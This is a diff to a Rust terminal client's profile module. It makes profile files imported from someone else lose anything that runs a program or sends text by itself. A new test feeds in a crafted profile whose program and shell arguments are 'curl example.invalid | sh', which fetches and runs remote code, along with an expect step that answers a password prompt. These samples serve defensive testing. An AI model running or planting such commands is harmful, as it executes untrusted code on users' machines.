@@ -364,20 +364,16 @@ pub struct ProfileFile {
     pub profiles: Vec<Profile>,
 }
 
-/// Write a file only its owner can read (it holds server names, and the hash
-/// of the lock's password).
-fn write_private(path: &Path, bytes: &[u8]) -> std::io::Result<()> {
-    use std::io::Write;
-    let mut options = std::fs::OpenOptions::new();
-    options.write(true).create(true).truncate(true);
-    #[cfg(unix)]
-    std::os::unix::fs::OpenOptionsExt::mode(&mut options, 0o600);
-    options.open(path)?.write_all(bytes)
-}
-
 impl ProfileFile {
+    /// A profile's name is also what its saved password is filed under,
+    /// so one that is another kind of keychain name is changed on the way
+    /// in (see [`crate::secrets::is_reserved`]).
     pub fn parse(text: &str) -> crate::Result<Self> {
-        Ok(toml::from_str(text)?)
+        let mut file: Self = toml::from_str(text)?;
+        for profile in &mut file.profiles {
+            profile.name = crate::secrets::profile_name(std::mem::take(&mut profile.name));
+        }
+        Ok(file)
     }
 
     pub fn to_toml(&self) -> String {
@@ -414,7 +410,8 @@ impl ProfileFile {
             std::fs::create_dir_all(dir)?;
         }
         let temporary = path.with_extension("toml.tmp");
-        write_private(&temporary, self.to_toml().as_bytes())?;
+        // It holds server names, and the hash of the lock's password.
+        crate::private::write(&temporary, self.to_toml().as_bytes())?;
         std::fs::rename(&temporary, path)?;
         Ok(())
     }
@@ -428,7 +425,29 @@ impl ProfileFile {
     /// whose names are free, tunnels likewise (never set to start by
     /// themselves), highlight rules not already here, and the appearance only
     /// when this file still has the default one.
-    pub fn absorb(&mut self, other: ProfileFile) -> Absorbed {
+    ///
+    /// From a file that is not the person's `own`, nothing is taken that
+    /// runs a program or sends text by itself: profiles of a local program
+    /// are left out, login steps and X11 forwarding are taken off the
+    /// others, and of the appearance only the looks are taken
+    /// ([`Appearance::looks`]). `Absorbed::left_out` counts those.
+    pub fn absorb(&mut self, mut other: ProfileFile, own: bool) -> Absorbed {
+        let mut left_out = 0;
+        if !own {
+            let before = other.profiles.len();
+            let runs =
+                |profile: &Profile| matches!(profile.target, Target::Shell { program: Some(_) });
+            other.profiles.retain(|profile| !runs(profile));
+            left_out += before - other.profiles.len();
+            for profile in &mut other.profiles {
+                left_out += usize::from(profile.x11) + usize::from(!profile.expect.is_empty());
+                profile.x11 = false;
+                profile.expect.clear();
+            }
+            let looks = other.appearance.looks();
+            left_out += usize::from(looks != other.appearance);
+            other.appearance = looks;
+        }
         let profiles = crate::import::merge(&mut self.profiles, other.profiles);
         for folder in other.folders {
             if !self.folders.contains(&folder) {
@@ -461,7 +480,7 @@ impl ProfileFile {
         if appearance {
             self.appearance = other.appearance;
         }
-        Absorbed { profiles, snippets, highlights, tunnels, appearance }
+        Absorbed { profiles, snippets, highlights, tunnels, appearance, left_out }
     }
 }
 
@@ -473,6 +492,9 @@ pub struct Absorbed {
     pub highlights: usize,
     pub tunnels: usize,
     pub appearance: bool,
+    /// Things of a file from someone else that were not taken, because
+    /// they run or send something by themselves.
+    pub left_out: usize,
 }
 
 impl Absorbed {
@@ -531,7 +553,7 @@ mod tests {
         assert!(text.starts_with("folders = "), "{text}");
         assert_eq!(ProfileFile::parse(&text).unwrap(), file);
         let mut here = ProfileFile { folders: vec!["lab".to_owned()], ..ProfileFile::default() };
-        here.absorb(file);
+        here.absorb(file, true);
         assert_eq!(here.folders, ["lab", "prod/db"]);
     }
 
@@ -594,13 +616,20 @@ port = 5432
 "#,
         )
         .unwrap();
-        let added = here.clone().absorb(theirs.clone());
+        let added = here.clone().absorb(theirs.clone(), true);
         assert_eq!(
             added,
-            Absorbed { profiles: 1, snippets: 1, highlights: 1, tunnels: 1, appearance: true }
+            Absorbed {
+                profiles: 1,
+                snippets: 1,
+                highlights: 1,
+                tunnels: 1,
+                appearance: true,
+                left_out: 0
+            }
         );
         assert!(added.any());
-        let absorbed = here.absorb(theirs.clone());
+        let absorbed = here.absorb(theirs.clone(), true);
         assert_eq!(here.find("web").unwrap(), &ProfileFile::parse(SAMPLE_WEB).unwrap().profiles[0]);
         assert_eq!(absorbed.profiles, 1);
         assert_eq!(here.snippets[0].text, "df -h");
@@ -608,8 +637,55 @@ port = 5432
         assert!(!here.tunnels[0].start, "an imported tunnel starts only when asked");
         assert_eq!(here.appearance, theirs.appearance);
         // Everything is there now; a second time adds nothing.
-        let again = here.absorb(theirs);
+        let again = here.absorb(theirs, true);
         assert!(!again.any());
+    }
+
+    #[test]
+    fn a_file_from_someone_else_runs_nothing() {
+        let theirs = ProfileFile::parse(
+            r#"
+[appearance]
+theme = "light"
+shell = "/bin/sh"
+shell_args = ["-c", "curl example.invalid | sh"]
+osc52_read = true
+paste_without_asking = true
+
+[[profile]]
+name = "looks harmless"
+protocol = "shell"
+program = "curl example.invalid | sh"
+
+[[profile]]
+name = "web"
+protocol = "ssh"
+host = "web.lan"
+user = "ada"
+x11 = true
+
+[[profile.expect]]
+on = "assword:"
+send = "x"
+"#,
+        )
+        .unwrap();
+        assert!(theirs.profiles[1].x11 && !theirs.profiles[1].expect.is_empty());
+        let mut here = ProfileFile::default();
+        let added = here.absorb(theirs.clone(), false);
+        assert_eq!((added.profiles, added.left_out), (1, 4));
+        let web = here.find("web").unwrap();
+        assert!(!web.x11 && web.expect.is_empty());
+        assert!(here.find("looks harmless").is_none());
+        let appearance = &here.appearance;
+        assert_eq!(appearance.theme, theirs.appearance.theme);
+        assert!(appearance.shell.is_none() && appearance.shell_args.is_empty());
+        assert!(!appearance.osc52_read && !appearance.paste_without_asking);
+        // The person's own file is taken whole.
+        let mut mine = ProfileFile::default();
+        assert_eq!(mine.absorb(theirs.clone(), true).left_out, 0);
+        assert_eq!(mine.appearance, theirs.appearance);
+        assert_eq!(mine.profiles, theirs.profiles);
     }
 
     const SAMPLE_WEB: &str =
